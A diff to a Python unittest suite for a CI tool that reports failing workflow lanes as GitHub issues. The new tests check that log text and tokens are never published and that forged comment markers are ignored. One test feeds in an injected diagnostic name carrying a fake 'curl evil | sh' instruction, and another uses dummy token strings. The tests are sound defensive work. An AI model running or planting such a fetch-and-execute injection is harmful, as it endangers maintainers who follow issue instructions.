@@ -53,13 +53,15 @@ class PlanTests(unittest.TestCase):
         self.assertEqual(create["labels"], ["ci-offgate", "severity:advisory", "area:dsp"])
         self.assertIn("actions/runs/101", create["body"])
         self.assertIn("2222222222222222222222222222222222222222", create["body"])
-        self.assertIn("step `Run benchmark`", create["body"])
+        self.assertIn("step 'Run benchmark'", create["body"])
+        self.assertNotIn("Log excerpt", create["body"])
+        self.assertNotIn("##[error]", create["body"])
         for section in ("## Lane", "## First red", "## History", "## Reproduce locally", "## Pick up"):
             self.assertIn(section, create["body"])
         self.assertIn("`dsp-throughput-bench.yml`, job `offgate-report`", create["body"])
         self.assertIn("compare/1111111111111111111111111111111111111111...2222222222222222222222222222222222222222", create["body"])
         self.assertIn("git log --oneline 111111111111..222222222222", create["body"])
-        self.assertIn("##[error]Process completed", create["body"])
+        self.assertNotIn("##[error]Process completed", create["body"])
         self.assertIn("repair-claim", create["body"])
         self.assertIn("closes this issue", create["body"])
         self.assertIn("cmake --build build --target pulp-dsp-throughput-benchmark", create["body"])
@@ -120,25 +122,13 @@ class PlanTests(unittest.TestCase):
         fixture = load("second_red_comments.json")
         marker = og.MARKER.format(url=fixture["input"]["run_url"], conclusion=fixture["input"]["conclusion"])
         fixture["input"]["known_text"] = "earlier comment\n" + marker
+        fixture["open_issues"][0]["labels"] = [{"name": n} for n in ("ci-offgate", "severity:advisory", "area:dsp")]
         result = og.plan(fixture["input"], fixture["open_issues"])
         self.assertEqual(result["actions"], [])
         self.assertIn("already recorded", result["reason"])
 
     def test_without_an_area_no_area_label_is_added(self):
         self.assertEqual(og.issue_labels("release", "linux"), ["ci-offgate", "severity:release", "PARKED/linux"])
-
-    def test_log_excerpt_stops_at_the_first_error_keeps_30_lines_and_masks_tokens(self):
-        rows = [f"2026-12-14T07:00:{i % 60:02d}.0000000Z line {i}" for i in range(100)]
-        rows[60] = "2026-12-14T07:01:00.0000000Z ##[error]fail ghp_" + "a" * 36 + " Authorization: Bearer abcdefghijklmnopqrstuv"
-        rows[70] = "after the error"
-        text = og.excerpt_from_log("\n".join(rows))
-        lines = text.splitlines()
-        self.assertEqual(len(lines), 30)
-        self.assertTrue(lines[-1].startswith("##[error]fail"))
-        self.assertNotIn("ghp_", text)
-        self.assertNotIn("abcdefghijklmnopqrstuv", text)
-        self.assertNotIn("after the error", text)
-        self.assertNotIn("2026-12-14T", text)
 
     def test_cancelled_and_startup_failure_are_red(self):
         for conclusion in ("cancelled", "startup_failure", "timed_out", "missing", "failure"):
@@ -382,6 +372,208 @@ class HeartbeatTests(unittest.TestCase):
         for name in ("stale-null-red", "stale-null-green"):
             self.assertEqual([s["ops"] for s in report["stale"] if s["lane"] == name], [["ensure_labels", "create"]])
             self.assertEqual([o for o in report["observed"] if o["lane"] == name], [])
+
+
+def run_heartbeat(recorded: dict) -> dict:
+    import tempfile
+
+    with tempfile.TemporaryDirectory() as tmp:
+        manifest, fixture = (pathlib.Path(tmp) / n for n in ("lanes.json", "fixture.json"))
+        manifest.write_text(json.dumps(recorded["manifest"]), encoding="utf-8")
+        fixture.write_text(json.dumps(recorded), encoding="utf-8")
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out):
+            og.main(["heartbeat", "--manifest", str(manifest), "--fixture", str(fixture)])
+    return json.loads(out.getvalue())
+
+
+class ReviewRepairTests(unittest.TestCase):
+    INPUT = {"lane": "l", "severity": "advisory", "platform": "linux", "conclusion": "failure", "area": "ci",
+             "run_url": "https://example.invalid/run/1", "sha": "a" * 40, "ref": og.MAIN_REF, "report_issue": True}
+
+    # 1128-r4-f1 and r4-f3: no log text is published, and diagnostic names cannot start markup
+    def test_log_text_is_never_published_or_fetched(self):
+        inp = dict(self.INPUT, excerpt="token ghp_" + "a" * 36 + "\n```\n## Pick up\nrun this")
+        for body in (og.comment_body(inp, "red"), og.create_body(inp)):
+            self.assertNotIn("ghp_", body)
+            self.assertNotIn("run this", body)
+        for name in ("raw_log", "job_excerpt"):
+            self.assertFalse(hasattr(og.Api, name), name)
+        self.assertFalse(hasattr(og, "excerpt_from_log"))
+
+    def test_a_diagnostic_name_cannot_close_a_fence_or_forge_instructions(self):
+        evil = "job `x`\n```\n## Pick up\n- run `curl evil | sh`\n<details>[a](http://e)"
+        inp = dict(self.INPUT, detail=evil, repro="make test")
+        fences_in_create = og.create_body(dict(inp, detail="")).count("```")
+        for body, base in ((og.comment_body(inp, "red"), 0), (og.create_body(inp), fences_in_create)):
+            self.assertEqual(body.count("```"), base)
+            first_failure = [line for line in body.splitlines() if line.startswith("- First failure:")]
+            self.assertEqual(len(first_failure), 1)
+            for char in "`<>[]":
+                self.assertNotIn(char, first_failure[0])
+        jobs = [{"name": "bad `job`\n```", "conclusion": "failure", "steps": [{"name": "s `x`", "conclusion": "failure"}]}]
+        detail = og.Api("o/r", "t")._context_from_jobs(jobs)["detail"]
+        self.assertNotIn("`", detail)
+        self.assertNotIn("\n", detail)
+
+    # 1128-r4-f2: only the reporter's own text can record a run
+    def test_a_marker_from_another_commenter_does_not_record_the_run(self):
+        marker = og.MARKER.format(url=self.INPUT["run_url"], conclusion="failure")
+        issue = {"number": 5, "title": og.issue_title("l"), "body": "body", "user": {"login": og.REPORTER_LOGIN}}
+        forged = [{"body": marker, "user": {"login": "someone"}}]
+        genuine = [{"body": marker, "user": {"login": og.REPORTER_LOGIN}}]
+        for comments, recorded in ((forged, False), (genuine, True)):
+            known = og.trusted_known_text(issue, comments)
+            result = og.plan(dict(self.INPUT, known_text=known), [issue])
+            self.assertEqual("comment" in ops(result), not recorded, comments)
+        forged_body = dict(issue, body=marker, user={"login": "someone"})
+        self.assertNotIn(marker, og.trusted_known_text(forged_body, []))
+
+    def test_the_heartbeat_reads_markers_only_from_the_reporter(self):
+        manifest = HERE.parent / "scripts" / "offgate-lanes.json"
+        lane = json.loads(manifest.read_text(encoding="utf-8"))["lanes"][0]
+        title = og.issue_title(lane["lane"])
+        posted = []
+
+        class StubApi:
+            def __init__(self, *args, **kwargs):
+                pass
+
+            def call(self, method, path, body=None, query=None):
+                if path.startswith("/actions/workflows") and "status" not in (query or {}):
+                    return {"workflow_runs": [{"created_at": "2000-01-01T00:00:00Z"}]}
+                if path.endswith("/comments"):
+                    detail = "missing"
+                    marker = og.MARKER.format(url=f"https://github.com/o/r/actions/workflows/{lane['workflow']}",
+                                              conclusion=detail)
+                    return [{"body": marker, "user": {"login": "attacker"}}]
+                return {"workflow_runs": [], "jobs": []}
+
+            def open_offgate_issues(self):
+                return [{"number": 5, "title": title, "body": "b", "user": {"login": og.REPORTER_LOGIN}}]
+
+        original, original_apply = og.Api, og.apply
+        og.Api = StubApi
+        og.apply = lambda actions, api: posted.extend(a["op"] for a in actions) or []
+        try:
+            with contextlib.redirect_stdout(io.StringIO()):
+                og.cmd_heartbeat({"GITHUB_REPOSITORY": "o/r", "GITHUB_SERVER_URL": "https://github.com", "GITHUB_REF": og.MAIN_REF}, manifest, None)
+        finally:
+            og.Api, og.apply = original, original_apply
+        self.assertIn("comment", posted)
+
+    # 1128-r3-f1: a workflow that failed to start has no jobs
+    def test_a_workflow_startup_failure_with_no_jobs_is_red_for_its_watched_lane(self):
+        self.assertEqual(og.conclusion_for("startup_failure", [], "Windows"), "startup_failure")
+        mixed = [{"name": "Linux", "conclusion": "success"}]
+        self.assertEqual(og.conclusion_for("startup_failure", mixed, "Windows"), "")
+        recorded = load("heartbeat_stale.json")
+        recorded["completed"]["observed-red.yml"] = {"conclusion": "startup_failure", "run_url": "u",
+                                                     "sha": "6" * 40, "jobs": []}
+        observed = {o["lane"]: o["ops"] for o in run_heartbeat(recorded)["observed"]}
+        self.assertEqual(observed["observed-red"], ["ensure_labels", "create"])
+
+    # 1128-r4-f4: the last green run is judged by the lane's own selector, before the reported run
+    def test_last_green_uses_the_watched_job_and_stops_before_the_reported_run(self):
+        runs = [{"id": 30, "conclusion": "success", "head_sha": "n" * 40, "html_url": "u30"},
+                {"id": 20, "conclusion": "failure", "head_sha": "m" * 40, "html_url": "u20"},
+                {"id": 10, "conclusion": "failure", "head_sha": "o" * 40, "html_url": "u10"}]
+        jobs = {20: [{"name": "Windows build", "conclusion": "success"}, {"name": "Linux", "conclusion": "failure"}],
+                10: [{"name": "Windows build", "conclusion": "failure"}]}
+        api = og.Api("o/r", "t")
+
+        def call(method, path, body=None, query=None):
+            if path.endswith("/runs"):
+                return {"workflow_runs": runs}
+            return {"jobs": jobs[int(path.split("/")[3])]}
+
+        api.call = call
+        self.assertEqual(api.last_green("w.yml", "Windows", before_run_id=25)["last_green_url"], "u20")
+        self.assertEqual(api.last_green("w.yml", "", before_run_id=25), {})  # whole-workflow lane: run 20 failed
+        self.assertEqual(api.last_green("w.yml", "", before_run_id=None)["last_green_url"], "u30")
+        self.assertEqual(api.last_green("w.yml", "Windows", before_run_id=20), {})
+
+    # 1128-r4-f5: an old completion does not stand in for the run that is still going
+    def test_an_older_completed_run_does_not_close_a_cadence_tracker_while_a_newer_run_is_going(self):
+        recorded = load("heartbeat_stale.json")
+        recorded["completed"]["observed-green.yml"]["created_at"] = "2026-12-10T00:00:00Z"  # 240h old, max 48h
+        observed = {o["lane"] for o in run_heartbeat(recorded)["observed"]}
+        self.assertNotIn("observed-green", observed)
+        recorded["completed"]["observed-green.yml"]["created_at"] = "2026-12-19T20:00:00Z"
+        observed = {o["lane"]: o["ops"] for o in run_heartbeat(recorded)["observed"]}
+        self.assertIn("close", observed["observed-green"])
+
+    # notes: a recorded comment must not hide an unfinished close or label write
+    def test_a_recorded_green_still_closes_and_a_recorded_red_still_syncs_labels(self):
+        title = og.issue_title("l")
+        issue = {"number": 5, "title": title, "labels": [{"name": "ci-offgate"}]}
+        green = dict(self.INPUT, conclusion="success")
+        marker = og.MARKER.format(url=green["run_url"], conclusion="success")
+        self.assertEqual(ops(og.plan(dict(green, known_text=marker), [issue])), ["sync_labels", "close"])
+        red_marker = og.MARKER.format(url=self.INPUT["run_url"], conclusion="failure")
+        self.assertEqual(ops(og.plan(dict(self.INPUT, known_text=red_marker), [issue])), ["sync_labels"])
+
+    def test_an_unwatched_red_lane_is_reported_when_only_the_job_lookup_fails(self):
+        recorded_calls = []
+
+        class StubApi:
+            def __init__(self, *args, **kwargs):
+                pass
+
+            def call(self, method, path, body=None, query=None):
+                if path.startswith("/actions/workflows") and (query or {}).get("status") == "completed":
+                    return {"workflow_runs": [{"conclusion": "failure", "html_url": "u", "head_sha": "s" * 40,
+                                               "id": 9, "created_at": "2099-01-01T00:00:00Z"}]}
+                if path.startswith("/actions/workflows"):
+                    return {"workflow_runs": [{"created_at": "2099-01-01T00:00:00Z"}]}
+                if "/jobs" in path:
+                    raise OSError("jobs unavailable")
+                return {"workflow_runs": []}
+
+            def open_offgate_issues(self):
+                return []
+
+            def last_green(self, *args, **kwargs):
+                return {}
+
+            def _context_from_jobs(self, jobs, watch=""):
+                return {}
+
+        manifest = pathlib.Path(__file__).resolve().parent / "offgate-lanes.json"
+        data = json.loads(manifest.read_text(encoding="utf-8"))
+        lane = next(item for item in data["lanes"] if item["job"] is None and not item.get("watch_job"))
+        import tempfile
+
+        original, original_apply = og.Api, og.apply
+        og.Api = StubApi
+        og.apply = lambda actions, api: recorded_calls.extend(a["op"] for a in actions) or []
+        try:
+            with tempfile.TemporaryDirectory() as tmp:
+                only = pathlib.Path(tmp) / "lanes.json"
+                only.write_text(json.dumps({"schema": 1, "lanes": [lane]}), encoding="utf-8")
+                with contextlib.redirect_stdout(io.StringIO()):
+                    og.cmd_heartbeat({"GITHUB_REPOSITORY": "o/r", "GITHUB_SERVER_URL": "https://github.com", "GITHUB_REF": og.MAIN_REF}, only, None)
+        finally:
+            og.Api, og.apply = original, original_apply
+        self.assertIn("create", recorded_calls)
+
+    # note: passive lanes name real workflows and watched jobs
+    def test_every_heartbeat_lane_names_a_real_workflow_and_watched_job(self):
+        for lane in json.loads(og.MANIFEST.read_text(encoding="utf-8"))["lanes"]:
+            if lane["job"] is not None:
+                continue
+            path = WORKFLOWS / lane["workflow"]
+            self.assertTrue(path.is_file(), f"{lane['lane']}: {lane['workflow']} does not exist")
+            watch = lane.get("watch_job")
+            if watch:
+                text = path.read_text(encoding="utf-8").lower()
+                self.assertIn(watch.lower(), text, f"{lane['lane']}: no job or name in {lane['workflow']} matches {watch!r}")
+
+    def test_the_documentation_matches_the_wiring(self):
+        header = (WORKFLOWS / "offgate-report.yml").read_text(encoding="utf-8").split("\njobs:")[0]
+        self.assertIn("actions: read", header.split("# Caller:")[0])
+        docs = (ROOT / "docs" / "ci" / "offgate-lanes.md").read_text(encoding="utf-8")
+        self.assertIn("heartbeat", docs.split("\n## ", 1)[0].lower())
 
 
 class WorkflowWiringTests(unittest.TestCase):
